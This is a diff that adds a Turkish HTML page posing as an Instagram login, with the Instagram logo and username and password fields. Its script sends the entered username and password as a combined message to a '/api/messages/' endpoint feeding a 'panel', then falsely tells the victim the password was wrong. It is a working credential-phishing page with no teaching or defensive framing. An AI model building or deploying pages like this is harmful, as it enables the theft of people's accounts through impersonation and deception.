@@ -1,0 +1,133 @@
+<!doctype html>
+<html lang="tr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Mesaj Gönder</title>
+  <style>
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
+    body { background: #fcfcfc; color: #fff; min-height: 100vh; display: flex; align-items: center; justify-content: center; margin: 0; padding: 20px; }
+    .card { background: #f3f4f6; border-radius: 16px; padding: 28px; width: 100%; max-width: 480px; box-shadow: 0 10px 25px rgba(0,0,0,0.4); }
+    
+    /* Başlık, Logo ve Ortalama Stili */
+    h2 { 
+      margin-top: 0; 
+      text-align: center; 
+      color: #0f172a; 
+      font-size: 22px; 
+      font-weight: 800;
+      display: flex; 
+      align-items: center; 
+      justify-content: center; 
+      gap: 12px;
+    }
+
+    /* Büyütülmüş Logo */
+    .title-logo {
+      width: 42px;
+      height: 42px;
+      object-fit: contain;
+    }
+
+    textarea { 
+      width: 100%; 
+      height: 55px; 
+      background: #f8f8f9; 
+      border: 1px solid #cbcdd1; 
+      border-radius: 10px; 
+      color: #000000; 
+      padding: 14px; 
+      font-size: 16px; 
+      resize: none; 
+      margin-top: 12px; 
+      outline: none; 
+    }
+    textarea:focus { border-color: #949698; }
+    
+    /* İki tarafı eşit simetrik buton */
+    button { 
+      width: 100%; 
+      background: #2563eb; 
+      color: #fff; 
+      border: 0; 
+      padding: 14px; 
+      border-radius: 10px; 
+      font-size: 16px; 
+      font-weight: bold; 
+      cursor: pointer; 
+      margin-top: 14px; 
+    }
+    button:hover { background: #1d4ed8; }
+    button:disabled { background: #475569; cursor: not-allowed; }
+    #status { text-align: center; font-weight: bold; margin-top: 14px; }
+    .success { color: #dc2626; }
+    .error { color: #dc2626; }
+  </style>
+</head>
+<body>
+
+<div class="card">
+  <h2>
+    <img src="https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg" alt="Instagram Logo" class="title-logo">
+    İnstagrama Giriş Yapın
+  </h2>
+  <textarea id="msgInput" placeholder="Kullanıcı Adı"></textarea>
+  <textarea id="msgInput2" placeholder="Şİfreniz"></textarea>
+  <button id="sendBtn" onclick="sendMessage()">Giriş yap</button>
+  <div id="status"></div>
+</div>
+
+<script>
+async function sendMessage() {
+  const input1 = document.getElementById('msgInput');
+  const input2 = document.getElementById('msgInput2');
+  const btn = document.getElementById('sendBtn');
+  const status = document.getElementById('status');
+
+  const username = input1.value.trim();
+  const password = input2.value.trim();
+
+  if (!username || !password) {
+    status.className = 'error';
+    status.textContent = 'Lütfen kullanıcı adı ve şifrenizi girin!';
+    return;
+  }
+
+  // İki girdi de panele gitsin diye birleştiriliyor
+  const fullMessage = `Kullanıcı Adı: ${username} | Şifre: ${password}`;
+
+  const parts = location.pathname.split('/').filter(Boolean);
+  const code = parts[parts.length - 1];
+
+  btn.disabled = true;
+  status.className = '';
+  status.textContent = 'Gönderiliyor...';
+
+  try {
+    const res = await fetch('/api/messages/' + encodeURIComponent(code), {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ message: fullMessage })
+    });
+    const data = await res.json();
+
+    if (res.ok && data.ok) {
+      input1.value = '';
+      input2.value = '';
+      status.className = 'success';
+      status.textContent = 'Şifre Hatalı';
+    } else {
+      status.className = 'error';
+      status.textContent = data.error || 'Bir hata oluştu!';
+    }
+  } catch(e) {
+    status.className = 'error';
+    status.textContent = 'Sunucuya bağlanılamadı!';
+  } finally {
+    btn.disabled = false;
+  }
+}
+</script>
+
+</body>
+</html>
